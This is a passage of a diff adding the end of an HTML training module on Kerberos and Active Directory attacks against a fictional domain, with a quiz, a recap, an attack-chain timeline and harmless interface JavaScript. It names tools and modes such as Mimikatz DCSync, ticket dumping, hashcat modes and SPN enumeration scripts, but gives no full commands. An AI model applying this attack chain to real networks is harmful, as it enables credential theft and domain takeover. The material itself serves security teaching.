+        <div class="quiz-opt" onclick="answer(this,'correct','Correct! After gaining DC access via Pass-the-Ticket, the attacker uses DCSync (Mimikatz lsadump::dcsync) to extract the KRBTGT hash and then forges a Golden Ticket for permanent domain persistence.')">DCSync to extract KRBTGT → forge Golden Ticket for persistence ✓</div>
+        <div class="quiz-opt" onclick="answer(this,'wrong','Kerberoasting would happen earlier in the chain, before DC access.')">Return to Kerberoasting</div>
+        <div class="quiz-opt" onclick="answer(this,'wrong','AS-REP Roasting is an earlier recon-phase attack.')">Perform AS-REP Roasting again</div>
+      </div>
+      <div class="quiz-result" id="qr-5"></div>
+    </div>
+  </div>
+
+  <div style="margin-top:24px;background:var(--bg2);border:1px solid var(--border);border-radius:10px;padding:20px;display:flex;align-items:center;justify-content:space-between">
+    <div style="font-family:'Sora',sans-serif;font-size:16px;font-weight:700">Score: <span id="scoreDisplay" style="color:var(--green)">0 / 6</span></div>
+    <button onclick="resetQuiz()" style="background:var(--card);border:1px solid var(--border);border-radius:8px;padding:10px 20px;color:var(--muted);font-family:'Sora',sans-serif;font-size:13px;cursor:pointer;transition:all 0.2s" onmouseover="this.style.borderColor='var(--green)'" onmouseout="this.style.borderColor='var(--border)'">Reset Quiz</button>
+  </div>
+</section>
+
+<!-- ░░░░░ SECTION 20: FINAL RECAP ░░░░░ -->
+<section class="section fade-in" id="recap">
+  <div class="section-header">
+    <div class="section-eyebrow">Section 20</div>
+    <h2 class="section-title">Final Recap</h2>
+    <p class="section-desc">If you understand which Kerberos phase each attack targets, this module succeeded. Each attack exploits a specific weakness in the authentication chain.</p>
+  </div>
+
+  <div class="recap-grid">
+    <div class="recap-card" style="--glow-color:rgba(6,182,212,0.1)">
+      <span class="recap-icon">🔎</span>
+      <div class="recap-attack">AS-REP Roasting</div>
+      <div class="recap-phase" style="color:var(--cyan)">Authentication Phase</div>
+      <div class="recap-desc">Exploits disabled pre-auth. No creds needed. Offline crack of AS-REP response.</div>
+    </div>
+    <div class="recap-card" style="--glow-color:rgba(245,158,11,0.1)">
+      <span class="recap-icon">⚙️</span>
+      <div class="recap-attack">Kerberoasting</div>
+      <div class="recap-phase" style="color:var(--amber)">TGS Phase</div>
+      <div class="recap-desc">Targets SPN accounts. TGS encrypted with service account password — crack offline.</div>
+    </div>
+    <div class="recap-card" style="--glow-color:rgba(139,92,246,0.1)">
+      <span class="recap-icon">🎟️</span>
+      <div class="recap-attack">Pass-the-Ticket</div>
+      <div class="recap-phase" style="color:var(--purple)">Ticket Cache</div>
+      <div class="recap-desc">Extracts tickets from LSASS. Injects and reuses — no password needed.</div>
+    </div>
+    <div class="recap-card" style="--glow-color:rgba(239,68,68,0.12)">
+      <span class="recap-icon">👑</span>
+      <div class="recap-attack">Golden Ticket</div>
+      <div class="recap-phase" style="color:var(--red)">Forged TGT</div>
+      <div class="recap-desc">KRBTGT hash stolen → forge any TGT → impersonate any user → domain dominance.</div>
+    </div>
+    <div class="recap-card" style="--glow-color:rgba(139,92,246,0.08)">
+      <span class="recap-icon">🌑</span>
+      <div class="recap-attack">Silver Ticket</div>
+      <div class="recap-phase" style="color:var(--purple)">Forged TGS</div>
+      <div class="recap-desc">Service account hash → forged TGS → stealthy service access bypassing DC.</div>
+    </div>
+    <div class="recap-card" style="--glow-color:rgba(6,182,212,0.08)">
+      <span class="recap-icon">📡</span>
+      <div class="recap-attack">LLMNR Poisoning</div>
+      <div class="recap-phase" style="color:var(--cyan)">Network Layer</div>
+      <div class="recap-desc">Intercepts DNS fallback broadcasts → captures NTLMv2 hashes with zero exploits.</div>
+    </div>
+    <div class="recap-card" style="--glow-color:rgba(16,185,129,0.08)">
+      <span class="recap-icon">🔑</span>
+      <div class="recap-attack">Pass-the-Hash</div>
+      <div class="recap-phase" style="color:var(--green)">NTLM Auth</div>
+      <div class="recap-desc">NTLM hash from LSASS → authenticate to remote systems without cracking.</div>
+    </div>
+    <div class="recap-card" style="--glow-color:rgba(239,68,68,0.08);border-color:rgba(239,68,68,0.2)">
+      <span class="recap-icon">🌐</span>
+      <div class="recap-attack" style="color:var(--red)">Domain Dominance</div>
+      <div class="recap-phase" style="color:var(--red)">End State</div>
+      <div class="recap-desc">hackverse.local fully compromised. Every system, every secret, every account accessible.</div>
+    </div>
+  </div>
+
+  <div style="margin-top:48px;background:var(--bg2);border:1px solid var(--border);border-radius:14px;padding:32px;text-align:center">
+    <div style="font-family:'Sora',sans-serif;font-size:22px;font-weight:800;margin-bottom:8px">Module Complete 🎯</div>
+    <p style="font-size:14px;color:var(--muted);max-width:600px;margin:0 auto;line-height:1.8">You've covered the full Kerberos attack surface — from initial reconnaissance through complete domain compromise. Understanding which phase each attack targets is the foundation of both offensive security and Active Directory defense.</p>
+    <div style="margin-top:24px;display:inline-flex;align-items:center;gap:8px;background:var(--green-glow);border:1px solid rgba(16,185,129,0.25);border-radius:8px;padding:12px 24px;font-family:'JetBrains Mono',monospace;font-size:12px;color:var(--green)">✓ hackverse.local Attack Chain — Fully Mastered</div>
+  </div>
+</section>
+
+</main>
+</div>
+
+<script>
+// ── Navigation ──
+function navClick(el){
+  document.querySelectorAll('.nav-item').forEach(n=>n.classList.remove('active'));
+  el.classList.add('active');
+}
+
+// ── Scroll spy & progress ──
+const sections=['intro','surface','trust','lsass','spns','krbtgt','chain-overview','enum','asrep','kerberoasting','ptt','golden','silver','llmnr','pth','matrix','fullchain','defense','assessment','recap'];
+function onScroll(){
+  const scrollPos=window.scrollY+200;
+  let current='intro';
+  sections.forEach(id=>{
+    const el=document.getElementById(id);
+    if(el&&el.offsetTop<=scrollPos)current=id;
+  });
+  document.querySelectorAll('.nav-item').forEach(n=>{
+    n.classList.remove('active');
+    if(n.getAttribute('href')==='#'+current)n.classList.add('active');
+  });
+  const total=document.documentElement.scrollHeight-window.innerHeight;
+  const pct=Math.round((window.scrollY/total)*100);
+  document.getElementById('progressFill').style.width=pct+'%';
+  document.getElementById('progressPct').textContent=pct+'%';
+
+  // Fade in sections
+  document.querySelectorAll('.fade-in').forEach(el=>{
+    if(el.getBoundingClientRect().top<window.innerHeight*0.9)el.classList.add('visible');
+  });
+}
+window.addEventListener('scroll',onScroll,{passive:true});
+onScroll();
+
+// ── Surface Detail Toggle ──
+const activeNodes={};
+function toggleSurface(key){
+  const detail=document.getElementById('detail-'+key);
+  const node=document.getElementById('node-'+key);
+  const wasVisible=detail.classList.contains('visible');
+  document.querySelectorAll('.surface-detail').forEach(d=>d.classList.remove('visible'));
+  document.querySelectorAll('.surface-node').forEach(n=>n.classList.remove('active'));
+  if(!wasVisible){detail.classList.add('visible');node.classList.add('active');}
+}
+
+// ── LSASS Extract Simulation ──
+function simulateExtract(){
+  const btn=document.getElementById('extractBtn');
+  const out=document.getElementById('extractOutput');
+  btn.classList.add('extracting');
+  btn.textContent='🔴 Extracting tickets from LSASS...';
+  setTimeout(()=>{
+    btn.textContent='✅ Tickets extracted — 5 tickets dumped';
+    out.style.display='block';
+  },1500);
+}
+
+// ── Timeline Stages ──
+const stageData=[
+  {title:'🔍 Phase 1: Enumeration',desc:'Before any attack can happen, the attacker must map the environment. This includes discovering valid usernames, finding accounts with SPNs, identifying users with pre-authentication disabled, and locating domain controllers.',right:'TECHNIQUES',cards:[{t:'kerbrute userenum',d:'Username discovery via Kerberos pre-auth errors — stealthy, no failed login events'},{t:'GetUserSPNs.py',d:'Enumerate all SPN accounts — finds Kerberoasting targets'},{t:'GetNPUsers.py',d:'Find users without pre-authentication — AS-REP Roasting targets'}]},
+  {title:'⚡ Phase 2: Credential Attacks',desc:'Using discovered targets, attackers extract encrypted Kerberos responses to crack offline. AS-REP Roasting requires no credentials; Kerberoasting requires a valid domain user. Both yield account passwords when successful.',right:'ATTACKS',cards:[{t:'AS-REP Roasting',d:'No creds needed — targets users with pre-auth disabled. Mode: hashcat -m 18200'},{t:'Kerberoasting',d:'Valid domain user required — targets SPN accounts. Mode: hashcat -m 13100'}]},
+  {title:'🎟️ Phase 3: Ticket Theft',desc:'After gaining access to a machine, attackers dump LSASS memory to extract Kerberos tickets. These are reused without needing the user\'s password — a direct exploitation of the Kerberos ticket-trust model.',right:'TECHNIQUE',cards:[{t:'Pass-the-Ticket',d:'Mimikatz sekurlsa::tickets — extract and inject valid TGTs/TGS to authenticate as victim'},{t:'LSASS Dump',d:'Access LSASS process → extract TGT, TGS, and session keys from ticket cache'}]},
+  {title:'🔮 Phase 4: Ticket Forgery',desc:'The most powerful phase. Attackers create their own Kerberos tickets rather than stealing existing ones. Requires compromise of critical secrets (KRBTGT hash for Golden; service account hash for Silver).',right:'FORGERY ATTACKS',cards:[{t:'Golden Ticket',d:'KRBTGT hash → forge TGT for any user → bypass KDC → full domain access'},{t:'Silver Ticket',d:'Service account hash → forge TGS for specific service → no DC logs → stealth access'}]},
+  {title:'🔒 Phase 5: Persistence',desc:'The attacker establishes long-term, resilient access. Golden Ticket attacks are particularly insidious — even after incident response and password resets, attackers retain access until KRBTGT is rotated twice.',right:'PERSISTENCE METHODS',cards:[{t:'Golden Ticket Persistence',d:'KRBTGT rotation (required twice) is the only defense. Tickets valid for 10 years by default'},{t:'Backdoor Accounts',d:'Create new domain admin accounts hidden in AD. Requires full forest recovery to clean.'}]},
+  {title:'💀 Phase 6: Domain Dominance',desc:'The attacker has achieved complete control of hackverse.local. Every system, every account, every secret is accessible. This is the endpoint of the Kerberos attack chain.',right:'IMPACT',cards:[{t:'Full Access',d:'DC01, SQL01, FS01, WEB01, HR-PC01 — all systems compromised'},{t:'Data Exfiltration',d:'All domain credentials, files, databases, email — everything accessible'},{t:'Destruction Capability',d:'Attacker can delete AD objects, corrupt databases, deploy ransomware domain-wide'}]}
+];
+let currentStage=0;
+function showStage(idx,el){
+  currentStage=idx;
+  document.querySelectorAll('.timeline-stage').forEach(s=>s.classList.remove('active'));
+  el.classList.add('active');
+  const d=stageData[idx];
+  const det=document.getElementById('stage-detail');
+  det.classList.add('visible');
+  document.getElementById('stage-title').textContent=d.title;
+  document.getElementById('stage-desc').textContent=d.desc;
+  const cards=d.cards.map(c=>`<div class="card mt-8"><div style="color:var(--green);font-family:'Sora',sans-serif;font-weight:700;font-size:13px">${c.t}</div><div class="card-text mt-8">${c.d}</div></div>`).join('');
+  document.getElementById('stage-attacks').innerHTML=`<div style="font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--dim);margin-bottom:12px;text-transform:uppercase">${d.right}</div>${cards}`;
+}
+
+// ── Quiz ──
+let score=0;
+const answered={};
+function answer(el,type,explanation){
+  const card=el.closest('.quiz-card');
+  const qIdx=Array.from(document.querySelectorAll('.quiz-card')).indexOf(card);
+  if(answered[qIdx])return;
+  answered[qIdx]=true;
+  el.classList.add(type==='correct'?'correct':'wrong');
+  if(type==='correct'){score++;document.getElementById('scoreDisplay').textContent=score+' / 6';}
+  const res=document.getElementById('qr-'+qIdx);
+  res.className='quiz-result show '+(type==='correct'?'correct-result':'wrong-result');
+  res.textContent=(type==='correct'?'✅ ':'❌ ')+explanation;
+}
+function resetQuiz(){
+  score=0;
+  Object.keys(answered).forEach(k=>delete answered[k]);
+  document.getElementById('scoreDisplay').textContent='0 / 6';
+  document.querySelectorAll('.quiz-opt').forEach(o=>{o.classList.remove('correct','wrong')});
+  document.querySelectorAll('.quiz-result').forEach(r=>{r.className='quiz-result';r.textContent='';});
+}
+
+// ── Copy terminal ──
+function copyTerminal(btn){
+  const terminal=btn.closest('.terminal');
+  const text=terminal.querySelector('.terminal-body').innerText;
+  navigator.clipboard.writeText(text).then(()=>{
+    btn.textContent='✅ Copied!';
+    setTimeout(()=>{btn.textContent='📋 Copy'},2000);
+  });
+}
+
+// ── Mobile hamburger ──
+// Keyboard shortcut: press 'n' to toggle sidebar
+document.addEventListener('keydown',e=>{
+  if(e.key==='n'||e.key==='N'){
+    const sb=document.getElementById('sidebar');
+    sb.style.display=sb.style.display==='none'?'flex':'none';
+  }
+});
+</script>
+</body>
+</html>
